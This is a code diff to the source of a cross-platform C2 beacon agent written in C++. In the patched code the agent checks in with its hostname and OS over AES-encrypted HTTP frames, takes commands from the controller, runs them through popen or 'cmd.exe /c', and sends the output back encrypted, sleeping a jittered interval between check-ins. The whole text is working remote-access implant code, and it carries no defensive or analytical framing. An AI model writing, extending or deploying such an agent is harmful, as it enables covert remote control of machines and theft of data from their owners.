@@ -3,7 +3,6 @@
 //every ifdef is to tell the compiler what to do for each OS since networking is different in windows than linux and mac
 //anything you don't understand ask me or ask jeeve's(jeeve's was a web engine before google) fun fact
 //we want platform independence 
-//plus wait soon i am writing a custom linux driver
 #ifdef _WIN32
     #include <winsock2.h>
     #include <ws2tcpip.h>
@@ -14,12 +13,14 @@
     #include <unistd.h>
 #endif
 
+#include <string>
 #include <cstdio>
 #include <cstdlib>
 #include <ctime> 
 #include <cstring>
 #include "net.h"
 #include "http.h"
+#include <vector>
 
 
 static const char*    C2_HOST      = "127.0.0.1";
@@ -74,15 +75,31 @@ socket_t connect_to_c2() {
     printf("[+] connected to %s:%d\n", C2_HOST, C2_PORT);
     return sock;
 }
-
-void get_hostname(char* buf, size_t buf_len) {
 #ifdef _WIN32
-    DWORD sz = (DWORD)buf_len;
-    if (!GetComputerName(buf, &sz)) strncpy(buf, "unknown-win", buf_len);
+    static constexpr AgentOS THIS_OS = AgentOS::WINDOWS;
 #else
-    if (gethostname(buf, buf_len)) strncpy(buf, "Unknown-linux", buf_len);
+    static constexpr AgentOS THIS_OS = AgentOS::LINUX;
 #endif
-    buf[buf_len - 1] = '\0';
+
+//self explanatory right here
+std::string get_hostname() {
+    char buf[256] = {};
+#ifdef _WIN32
+    DWORD sz = (DWORD)sizeof(buf);
+    if (!GetComputerNameA(buf, &sz)) strncpy(buf, "unknown-win", sizeof(buf) - 1);
+#else
+    if (gethostname(buf, sizeof(buf)) != 0) strncpy(buf, "unknown-linux", sizeof(buf) - 1);
+#endif
+    buf[sizeof(buf) - 1] = '\0';
+    return std::string(buf);
+}
+
+std::vector<uint8_t> build_checkin_payload(){
+    std::string hostname = get_hostname();
+    std::vector<uint8_t> payload;
+    payload.push_back(static_cast<uint8_t>(THIS_OS));
+    payload.insert(payload.end(), hostname.begin(), hostname.end());
+    return payload;
 }
 
 // ── jittered_sleep ────────────────────────────────────────────────────────────
@@ -122,13 +139,37 @@ void jittered_sleep() {
 #endif
 }
 
+// ── exec_command — new, replaces raw popen in beacon_loop ────────────────────
+// Explicit cmd.exe prefix on Windows prevents mingw from accidentally
+// routing commands through sh.exe if it's on PATH.
 
+std::string exec_command(const std::string& cmd) {
+#ifdef _WIN32
+    std::string full_cmd = "cmd.exe /c " + cmd;
+    FILE* pipe = _popen(full_cmd.c_str(), "r");
+#else
+    FILE* pipe = popen(cmd.c_str(), "r");
+#endif
+    if (!pipe) return "[!] exec failed\n";
+
+    std::string result;
+    char buf[256];
+    while (fgets(buf, sizeof(buf), pipe))
+        result += buf;
+
+#ifdef _WIN32
+    _pclose(pipe);
+#else
+    pclose(pipe);
+#endif
+    return result.empty() ? "[no output]\n" : result;
+}
 
 
 void beacon_loop() {
-    char hostname[256];
-    get_hostname(hostname, sizeof(hostname));
-    printf("[*] Agent Hostname: %s\n", hostname);
+    std::string hostname = get_hostname();
+    printf("[*] Agent Hostname: %s\n", hostname.c_str());
+    printf("[*] Agent OS: %s\n", THIS_OS == AgentOS::WINDOWS ? "Windows" : "Linux");
 
     while (true) {
         socket_t sock = connect_to_c2();
@@ -142,14 +183,14 @@ void beacon_loop() {
         // ── CHECKIN — encrypt hostname before sending ─────────────────────────
        // ── Build encrypted CHECKIN frame ─────────────────────────────────────
         // First build the raw TLV frame in a buffer, then wrap it in HTTP
-        uint32_t hostname_len = (uint32_t)strlen(hostname);
+        std::vector<uint8_t> checkin_plain = build_checkin_payload();
 
         // Encrypt hostname
-        uint8_t* enc_hostname = new uint8_t[hostname_len + 32];
-        int enc_len = aes_encrypt((uint8_t*)hostname, (int)hostname_len, enc_hostname);
+        uint8_t* enc_checkin = new uint8_t[checkin_plain.size() + 32];
+        int enc_len = aes_encrypt(checkin_plain.data(), (int)checkin_plain.size(),enc_checkin);
         if (enc_len < 0) {
             printf("[!] AES encrypt failed\n");
-            delete[] enc_hostname;
+            delete[] enc_checkin;
             platform_close_socket(sock);
             jittered_sleep();
             continue;
@@ -162,8 +203,8 @@ void beacon_loop() {
         frame_buf[0] = (uint8_t)MsgType::CHECKIN;
         uint32_t net_len = htonl((uint32_t)enc_len);
         memcpy(frame_buf + 1, &net_len, 4);
-        memcpy(frame_buf + 5, enc_hostname, enc_len);
-        delete[] enc_hostname;
+        memcpy(frame_buf + 5, enc_checkin, enc_len);
+        delete[] enc_checkin;
 
         // Send the TLV frame wrapped in an HTTP POST
         if (!http_send_request(sock, frame_buf, frame_len)) {
@@ -174,7 +215,8 @@ void beacon_loop() {
             continue;
         }
         delete[] frame_buf;
-        printf("[+] CHECKIN sent over HTTP\n");
+        printf("[+] CHECKIN sent (OS=%s host=%s\n",THIS_OS == AgentOS::WINDOWS ? "Windows" : "Linux", hostname.c_str());
+            
 
         // ── Read HTTP response — contains TLV frame ───────────────────────────
         uint8_t* http_body = nullptr;
@@ -229,56 +271,25 @@ void beacon_loop() {
             break;
 
         case MsgType::TASK: {
-            char cmd[512] = {0};
-            uint32_t copy_len = resp_len < sizeof(cmd) - 1 ? resp_len : sizeof(cmd) - 1;
-            memcpy(cmd, resp_buf, copy_len);
-            cmd[copy_len] = '\0';
-            printf("[*] Executing: %s\n", cmd);
-
-            char output[4096] = {0};
-            size_t total = 0;
-
-#ifdef _WIN32
-            FILE* pipe = _popen(cmd, "r");
-#else
-            FILE* pipe = popen(cmd, "r");
-#endif
-            if (!pipe) {
-                strncpy(output, "popen() failed", sizeof(output) - 1);
-                total = strlen(output);
-            } else {
-                size_t chunk;
-                while ((chunk = fread(output + total, 1,
-                                      sizeof(output) - total - 1, pipe)) > 0) {
-                    total += chunk;
-                    if (total >= sizeof(output) - 1) break;
-                }
-#ifdef _WIN32
-                _pclose(pipe);
-#else
-                pclose(pipe);
-#endif
-            }
-
-            printf("[*] Sending result (%zu bytes)\n", total);
-
-            // Close the current connection — RESULT goes on a new one
+            std::string cmd(reinterpret_cast<char*>(resp_buf), resp_len);
+            printf("[*] Executing: %s\n", cmd.c_str());
+            // exec_command handles the _WIN32 / Linux split internally
+            // No more #ifdef scattered through the TASK case
+            std::string output = exec_command(cmd);
+            printf("[*] Result (%zu bytes)\n", output.size());
             delete[] resp_buf;
             resp_buf = nullptr;
             platform_close_socket(sock);
 
-            // Open a new connection just for the RESULT
+            // Reconnect to send RESULT on fresh connection
             sock = connect_to_c2();
             if (sock == INVALID_SOCK) {
                 printf("[!] Failed to reconnect for RESULT\n");
                 jittered_sleep();
                 continue;
             }
-
-            // Encrypt the output
-            uint8_t* enc_result = new uint8_t[total + 32];
-            int enc_result_len = aes_encrypt((uint8_t*)output, (int)total,
-                                              enc_result);
+            uint8_t* enc_result = new uint8_t[output.size() + 32];
+            int enc_result_len = aes_encrypt((uint8_t*)output.data(), (int)output.size(), enc_result);
             if (enc_result_len < 0) {
                 printf("[!] AES encrypt failed on RESULT\n");
                 delete[] enc_result;
